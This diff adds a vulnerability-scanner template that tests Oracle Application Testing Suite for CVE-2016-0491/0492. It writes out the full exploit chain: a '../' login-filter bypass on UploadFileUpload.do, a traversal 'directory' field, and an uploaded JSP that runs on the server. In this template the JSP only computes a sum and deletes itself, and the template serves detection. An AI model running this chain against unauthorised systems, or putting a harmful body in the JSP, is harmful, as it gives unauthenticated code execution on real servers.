@@ -1,0 +1,163 @@
+# Oracle Application Testing Suite (OATS) 12.4.0.2 / 12.5.0.2 — authentication bypass
+# in the Load Testing for Web Apps (OLT) component plus arbitrary file upload
+# (CVE-2016-0491, CVE-2016-0492; the January 2016 CPU lists thirteen more CVEs in the
+# same product versions that this feed does not prove individually).
+#
+# The OLT servlet `UploadFileUpload.do` is protected by the login filter, but the
+# filter matches on the literal request path: `/olt/Login.do/../../olt/UploadFileUpload.do`
+# (a path that starts with the whitelisted Login.do) is let through and then resolved
+# by the container to the upload servlet. The servlet stores the multipart file under
+# the `directory` form field, which accepts `../` — so the file lands in the WebLogic
+# exploded war's `pages/` directory and is served (and run, for .jsp) from /olt/pages/.
+#
+# Detection (real, benign exploitation):
+#   1. Build a per-run token and two operands. The upload body is a JSP that prints
+#      NOCTIS<a+b>END (the source holds "a+b", never the sum) and then deletes its own
+#      file, so nothing is left on the target when the JSP runs (in the QoD 75 case the inert file stays).
+#   2. POST it to the bypass path with a raw TCP request (an HTTP client would
+#      normalise the `../` away), once with each of the two directory spellings
+#      (forward slashes, then Windows backslashes) of the exploded war.
+#   3. GET /olt/pages/noctis<tok>.jsp. NOCTIS<a+b>END in the reply proves the upload went
+#      through unauthenticated AND that the JSP ran (QoD 97).
+#   4. Fallback (QoD 75): the file is served back, but as text (the JSP source with the
+#      literal expression is returned, e.g. a front end that does not run JSP).
+#
+# Better than the NASL (2016/gb_owat_suite_multiple_vuln.nasl): the uploaded JSP computes
+# a per-run value server-side and removes itself, instead of leaving a static file behind,
+# and both path separators of the war directory are tried.
+#
+# CVSS: NVD publishes only CVSS v2 (6.4) for these CVEs; the issue's 6.5 is kept as the
+# v3 estimate of the same impact.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_owat_suite_multiple_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.809731, GPL-2.0-only). PoC: exploit-db 39691.
+uid: dda97c7a-6692-4f8d-8337-c740347b05db
+name: "Oracle Application Testing Suite OLT authentication bypass and arbitrary file upload (CVE-2016-0491, CVE-2016-0492)"
+description: |
+  Tests Oracle Application Testing Suite 12.4.0.2 / 12.5.0.2 (Load Testing for Web
+  Apps) for the authentication bypass and arbitrary file upload that CVE-2016-0491 and
+  CVE-2016-0492 describe. The test sends, to /olt/Login.do/../../olt/UploadFileUpload.do
+  over a raw connection, a multipart upload of a small JSP that prints a per-run
+  arithmetic result and deletes itself, then requests it from /olt/pages/. The computed
+  result in the reply confirms that an anonymous visitor could store and run a file in
+  the web application. If the file is only returned as text, a lower-confidence
+  finding is reported.
+cves: [CVE-2016-0491, CVE-2016-0492]
+cvss: 6.5
+severity: medium
+confidence_base: 0.30
+category: rce
+tags: [oracle, oats, enterprise-manager, auth-bypass, file-upload, rce, intrusive, web-abuse]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2016-0491"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2016-0492"
+  - "https://www.exploit-db.com/exploits/39691"
+  - "OpenVAS/Greenbone NASL 2016/gb_owat_suite_multiple_vuln.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ tok: rand_hex(8), a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-sum
+    action: script
+    code: 'm.a + m.b'
+    store_as: sum
+
+  # ── Loop group: one pass per spelling of the exploded war directory ──
+  # Pre-initialise every stored result the scripts read.
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: null}
+    loop:
+      over: ["../oats/servers/AdminServer/tmp/_WL_user/oats_ee/1ryhnd/war/pages", "..\\oats\\servers\\AdminServer\\tmp\\_WL_user\\oats_ee\\1ryhnd\\war\\pages"]
+      var: updir
+
+  # Multipart body: the fields UploadFileUpload.do expects plus the JSP.
+  - id: build-upload
+    action: script
+    code: |
+      let b = "--noctisOATS\r\n";
+      let f = |n, v| "Content-Disposition: form-data; name=\"" + n + "\"\r\n\r\n" + v + "\r\n--noctisOATS\r\n";
+      b += f.call("storage.extension", ".jsp");
+      b += f.call("fileName1", "noctis" + m.tok + ".jsp");
+      b += f.call("fileName2", "");
+      b += f.call("fileName3", "");
+      b += f.call("fileName4", "");
+      b += f.call("fileType", "*");
+      b += "Content-Disposition: form-data; name=\"file1\"; filename=\"noctis" + m.tok + ".jsp\"\r\nContent-Type: text/plain\r\n\r\n";
+      b += "NOCTIS<%= " + m.a + "+" + m.b + " %>END<% new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>\r\n--noctisOATS\r\n";
+      b += f.call("storage.repository", "Default");
+      b += f.call("storage.workspace", ".");
+      b += "Content-Disposition: form-data; name=\"directory\"\r\n\r\n" + updir + "\r\n--noctisOATS--\r\n";
+      "POST /olt/Login.do/../../olt/UploadFileUpload.do HTTP/1.0\r\nHost: " + target_host + "\r\nContent-Type: multipart/form-data; boundary=noctisOATS\r\nContent-Length: " + strlen(b) + "\r\n\r\n" + b
+    store_as: req
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{req}}"
+    timeout_secs: 8
+    store_as: up
+
+  - id: fetch
+    action: http_request
+    method: GET
+    path: "/olt/pages/noctis{{m.tok}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 8
+    store_as: page
+
+  - id: run-verify
+    action: script
+    code: |
+      let b = page.body;
+      if type_of(b) != "string" { false }
+      else { page.status == 200 && stridx(b, "NOCTIS" + sum + "END") >= 0 }
+    store_as: rce_hit
+
+  - id: rce-match
+    action: match
+    source: page.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "rce_hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Oracle Application Testing Suite OLT unauthenticated file upload and JSP execution"
+        description: "The Load Testing for Web Apps upload servlet is reachable without logging in through /olt/Login.do/../../olt/UploadFileUpload.do; an uploaded JSP in the pages directory was run by the server."
+        remediation: "Apply the Oracle Critical Patch Update of January 2016 for Oracle Application Testing Suite, and restrict network access to the OLT web interface."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "Unauthenticated upload + JSP execution confirmed: POST /olt/Login.do/../../olt/UploadFileUpload.do stored noctis{{m.tok}}.jsp, and GET /olt/pages/noctis{{m.tok}}.jsp returned NOCTIS{{sum}}END ({{m.a}}+{{m.b}} computed by the server; the file deleted itself)"
+
+  - id: stored-verify
+    action: script
+    code: |
+      let b = page.body;
+      if type_of(b) != "string" { false }
+      else { page.status == 200 && stridx(b, "<%= " + m.a + "+" + m.b + " %>") >= 0 }
+    store_as: stored_hit
+
+  # Fallback: the upload landed and is served back, but not executed.
+  - id: stored-match
+    action: match
+    source: page.body
+    pattern: "NOCTIS<%= [0-9]+\\+[0-9]+ %>END"
+    condition: "stored_hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "Oracle Application Testing Suite OLT accepts unauthenticated file uploads"
+        description: "The Load Testing for Web Apps upload servlet is reachable without logging in through /olt/Login.do/../../olt/UploadFileUpload.do and stores an attacker-supplied file in the web application's pages directory."
+        remediation: "Apply the Oracle Critical Patch Update of January 2016 for Oracle Application Testing Suite, and restrict network access to the OLT web interface."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /olt/Login.do/../../olt/UploadFileUpload.do (no login) stored noctis{{m.tok}}.jsp, which GET /olt/pages/noctis{{m.tok}}.jsp returns as text (the server did not run the JSP)"
